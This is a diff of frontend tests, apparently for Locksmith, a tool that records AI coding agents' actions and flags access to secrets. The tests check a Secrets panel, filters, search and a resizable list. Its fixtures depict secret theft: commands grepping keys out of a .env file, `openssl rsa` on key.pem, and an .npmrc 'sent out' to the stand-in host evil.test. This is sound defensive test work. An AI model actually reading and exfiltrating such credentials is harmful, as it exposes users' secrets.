+        ...run(8, ["openssl", "rsa"], { ...no, path: `${p}/key.pem` }),
+        { t: 9 * s, pid: 1, ...no, path: "the GitHub token" },
+      ]),
+    ],
+  };
+  render(<Page go={go} />);
+  const box = await screen.findByRole("region", { name: "Secrets" });
+  // One line for each kind. Of what was blocked, the file that is still exposed is first.
+  await within(box).findByText("1 still exposed");
+  const kinds = within(box).getAllByRole("button");
+  expect(kinds.map((l) => l.textContent)).toEqual([
+    "1 secret sent out.npmrc to evil.test",
+    "1 secret read.npmrc",
+    "7 secrets blocked.env, the GitHub token, key.pem and 4 more1 still exposed",
+  ]);
+
+  // The only one of its kind opens with it.
+  await userEvent.click(kinds[0]!);
+  expect(box).toHaveTextContent("It left this computer, so replace it.");
+  await userEvent.click(kinds[0]!);
+
+  await userEvent.click(kinds[2]!);
+  const list = within(within(box).getByRole("list", { name: "Blocked" }));
+  const line = (name: RegExp) => list.getByRole("button", { name });
+  expect(line(/^\.env/)).toHaveTextContent(/^\.env8 timesStill exposed/);
+  expect(line(/^key\.pem/)).toHaveTextContent(/^key\.pemMoved to workspace/);
+  expect(list.queryByRole("button", { name: /^c\.key/ })).not.toBeInTheDocument();
+  await userEvent.click(line(/^Show 2 more$/));
+  expect(line(/^c\.key/)).toBeInTheDocument();
+
+  await userEvent.click(line(/^\.env/));
+  const did = within(list.getByRole("list", { name: "Commands" }));
+  expect(did.getAllByText(/KEY_/).map((e) => e.textContent)).toEqual(
+    [7, 6, 5].map((n) => `grep KEY_${n} ~/invoices/.env`),
+  );
+  expect(did.getAllByText("2 times")).toHaveLength(3);
+  await userEvent.click(line(/^Show 1 more command$/));
+  expect(did.getByText("grep KEY_4 ~/invoices/.env")).toBeInTheDocument();
+  await userEvent.click(line(/^Open findings$/));
+  expect(go).toHaveBeenCalledWith("findings");
+  await userEvent.click(line(/^\.env/));
+
+  await userEvent.click(line(/^the GitHub token/i));
+  expect(list.getByText("The agent itself")).toBeInTheDocument();
+  await userEvent.click(line(/^old\.key/));
+  expect(box).toHaveTextContent("The recording does not say which command it was.");
+  await userEvent.click(line(/^Show fewer$/));
+  expect(list.queryByRole("button", { name: /^c\.key/ })).not.toBeInTheDocument();
+});
+
+test("a recording without secrets has no such section", async () => {
+  recordings = [changed];
+  bodies = { rec_2: [step(1, "one")] };
+  render(<Page go={() => {}} />);
+  await cards();
+  expect(screen.queryByRole("region", { name: "Secrets" })).not.toBeInTheDocument();
+});
+
+test("the list can be made narrower or wider, down to icons, and stays so", async () => {
+  const { unmount } = render(<Page go={() => {}} />);
+  const line = await screen.findByRole("separator", { name: "Resize the list" });
+  const is = (px: number) => expect(line).toHaveAttribute("aria-valuenow", String(px));
+  // No real pointer is down here.
+  line.setPointerCapture = () => {};
+  const drag = (by: number) => {
+    fireEvent.pointerDown(line, { button: 0, clientX: 500 });
+    fireEvent.pointerMove(line, { clientX: 500 + by });
+    fireEvent.pointerUp(line);
+    // Let go, it stays.
+    fireEvent.pointerMove(line, { clientX: 900 });
+  };
+  is(260);
+  drag(100);
+  is(360);
+  drag(900);
+  is(480);
+  drag(-280);
+  is(200);
+  // Further than a name fits, only the icons are left, and each is still named.
+  drag(-150);
+  is(56);
+  expect((await cards())[0]).toHaveTextContent("invoices");
+  await userEvent.dblClick(line);
+  is(260);
+  for (const [key, px] of [
+    ["Home", 56],
+    ["ArrowRight", 180],
+    ["ArrowRight", 200],
+    ["ArrowLeft", 180],
+    ["ArrowLeft", 56],
+    ["Enter", 260],
+    ["End", 480],
+    ["a", 480],
+  ] as const) {
+    fireEvent.keyDown(line, { key });
+    is(px);
+  }
+  unmount();
+  render(<Page go={() => {}} />);
+  expect(await screen.findByRole("separator", { name: "Resize the list" })).toHaveAttribute("aria-valuenow", "480");
+});
+
+test("what happened to a secret further back is loaded from its line", async () => {
+  recordings = [{ ...complete, id: "rec_b", secret_blocks: ["/p/.env"] }];
+  bodies = {
+    rec_b: [
+      jsonl([
+        { t: 1, pid: 1, do: "recording", agent: "Codex", platform: "linux", version: "0" },
+        { t: 1e9, pid: 1, do: "secret_read", path: "/p/.env", refused: true, by: "Locksmith" },
+      ]),
+      step(2, "two", long),
+    ],
+  };
+  render(<Page go={() => {}} />);
+  const box = await screen.findByRole("region", { name: "Secrets" });
+  await userEvent.click(within(box).getByRole("button", { name: /^1 secret blocked/ }));
+  expect(box).toHaveTextContent("It happened further back, which is not loaded yet.");
+  await userEvent.click(within(box).getByRole("button", { name: "Load older actions" }));
+  expect(await within(box).findAllByText("The agent itself")).toHaveLength(1);
+  // The time is beside the command, never on the line: only what is loaded has one.
+  expect(within(box).getByRole("button", { name: /^\.env/ })).not.toHaveTextContent(/\d:\d\d/);
+  expect(within(box).getByRole("list", { name: "Commands" })).toHaveTextContent(/\d:\d\d:\d\d/);
+});
+
+test("the Secrets filter shows only the recordings in which something was blocked", async () => {
+  recordings = [
+    complete,
+    { ...complete, id: "rec_r", secret_reads: ["/p/.env"] },
+    { ...complete, id: "rec_b", secret_blocks: ["/p/key.pem"] },
+  ];
+  render(<Page go={() => {}} />);
+  expect(await cards()).toHaveLength(3);
+  await userEvent.click(screen.getByRole("button", { name: /^Filter/ }));
+  await userEvent.click(await screen.findByRole("radio", { name: "Blocked" }));
+  await waitFor(() => expect(screen.getByText("1 recording matches")).toBeInTheDocument());
+  expect((await cards())[0]).toHaveTextContent("Blocked key.pem");
+  expect(looked.at(-1)).toMatchObject({ secrets: "true" });
+});
+
+test("the sidebar number counts what needs a look, until it was opened", async () => {
+  recordings = [
+    complete,
+    changed,
+    { ...complete, id: "rec_r", secret_reads: ["/p/.env"] },
+    { ...complete, id: "rec_t", secret_tries: ["/p/.env"] },
+  ];
+  localStorage.setItem("locksmith.recordings.seen", "not json");
+  const { result } = renderHook(() => useCount());
+  await waitFor(() => expect(result.current).toBe(3));
+  const { unmount } = render(<Page go={() => {}} />);
+  const items = await cards();
+  await userEvent.click(within(items[2]!).getByRole("button"));
+  await waitFor(() => expect(result.current).toBe(2));
+  unmount();
+  // More of it is new again.
+  recordings = recordings.map((r) => (r.id === "rec_r" ? { ...r, secret_reads: ["/p/.env", "/p/key.pem"] } : r));
+  window.dispatchEvent(new Event("focus"));
+  await waitFor(() => expect(result.current).toBe(3));
+});
+
+test("the sidebar shows no number when nothing was changed", async () => {
+  recordings = [complete];
+  const { result } = renderHook(() => useCount());
+  // Let the read settle, then confirm it stays undefined rather than 0.
+  await new Promise((r) => setTimeout(r, 10));
+  expect(result.current).toBeUndefined();
+});
+
+const search = (words: string) => userEvent.type(screen.getByRole("searchbox", { name: "Search recordings" }), words);
+const site = (body: string, times: number) => ({ kind: "site", body, times });
+
+test("one search goes over every recording, and shows what it found in each and only that when opened", async () => {
+  const s = 1e9;
+  const run = (pid: number, t: number, args: string[], host?: string) => [
+    { t: t * s, pid: 1, do: "start", child: pid },
+    { t: t * s, pid, do: "args", args },
+    ...(host ? [{ t: t * s, pid, do: "connect", to: "192.0.2.1:443", proto: "tcp", host }] : []),
+    { t: t * s + 1, pid, do: "end", code: 0 },
+  ];
+  bodies = {
+    rec_1: [
+      jsonl([
+        JSON.parse(begin),
+        ...run(5, 2, ["git", "push"], "github.com"),
+        ...run(6, 3, ["ls"]),
+        ...run(7, 4, ["gh", "api"], "api.github.com"),
+      ]),
+    ],
+  };
+  render(<Page go={() => {}} />);
+  await cards();
+  expect(screen.queryByRole("status")).not.toBeInTheDocument();
+  found = [
+    { ...complete, matches: [site("github.com", 2), site("api.github.com", 1)] },
+    { ...cut, matches: [site("api.github.com", 1)] },
+  ];
+  await search("github");
+  expect(await screen.findByText("2 recordings match")).toBeInTheDocument();
+  // Asked once, not for every letter.
+  expect(looked).toEqual([{ q: "github" }]);
+  const items = await cards();
+  expect(items[0]).toHaveTextContent("github.com, 2 times");
+  expect(items[1]).toHaveTextContent("api.github.com, once");
+  const timeline = () => screen.getByRole("list", { name: "What the agent did" });
+  expect(
+    within(timeline())
+      .getAllByRole("button")
+      .map((b) => b.textContent),
+  ).toEqual(["Ran gh api", "Ran git push"]);
+  await userEvent.click(screen.getByRole("button", { name: "Show everything" }));
+  expect(timeline()).toHaveTextContent("Codex started");
+  expect(screen.getByText("Newest first")).toBeInTheDocument();
+});
+
+test("filters are asked of the server together, and all of them can be cleared", async () => {
+  render(<Page go={() => {}} />);
+  await cards();
+  found = [];
+  await userEvent.click(screen.getByRole("button", { name: /^Filter/ }));
+  for (const box of ["Reached a site", "Failed", "Codex", "invoices"])
+    await userEvent.click(await screen.findByRole("checkbox", { name: box }));
+  await userEvent.click(screen.getByRole("radio", { name: "Last 7 days" }));
+  expect(await screen.findByText("No recording matches")).toBeInTheDocument();
+  await waitFor(() => expect(looked.at(-1)).toMatchObject({ did: "site,failed", agent: "Codex", project: "invoices" }));
+  const days = (Date.now() - Date.parse(looked.at(-1)!.since!)) / 86_400_000;
+  expect(Math.round(days)).toBe(7);
+  await userEvent.keyboard("{Escape}");
+  await userEvent.click(screen.getByRole("button", { name: "Clear filters" }));
+  await waitFor(async () => expect(await cards()).toHaveLength(2));
+});
+
+test("what matches further back is loaded by itself, and a project's name shows all of its recording", async () => {
+  bodies = { rec_1: [step(1, "one"), step(2, "two"), step(3, "three", long)], rec_3: [step(1, "one")] };
+  render(<Page go={() => {}} />);
+  await cards();
+  found = [{ ...complete, matches: [{ kind: "command", body: "one", times: 1 }] }, { ...cut }];
+  await search("one");
+  expect(await screen.findByRole("button", { name: "Ran one" })).toBeInTheDocument();
+  expect(screen.queryByRole("button", { name: /three/ })).not.toBeInTheDocument();
+  await userEvent.click(within((await cards())[1]!).getByRole("button"));
+  await screen.findByRole("button", { name: "Ran one" });
+  expect(screen.queryByRole("button", { name: "Show everything" })).not.toBeInTheDocument();
+});
+
+test("when the timeline has nothing that matches it says so, with a way to everything", async () => {
+  render(<Page go={() => {}} />);
+  await cards();
+  found = [{ ...complete, matches: [site("gone.test", 1)] }];
+  await search("gone");
+  expect(await screen.findByText("Nothing in the timeline matches.")).toBeInTheDocument();
+  await userEvent.click(screen.getByRole("button", { name: "Show everything" }));
+  expect(await screen.findByRole("list", { name: "What the agent did" })).toHaveTextContent("Codex started");
+});
+
+test("Home gets what was recorded, with the agents by the names the app has for them", async () => {
+  const run = { id: "a", folder: "/p", began: 1, last: 2, secrets: [] };
+  let all: unknown = [
+    { ...run, agent: "Copilot" },
+    { ...run, agent: "Codex" },
+  ];
+  mockApp((command: string) => (command === "plugin:recordings|recorded_here" ? all : null));
+  expect((await recorded())!.map((r) => r.agent)).toEqual(["GitHub Copilot", "Codex"]);
+  all = null; // nothing records here
+  expect(await recorded()).toBeNull();
+});
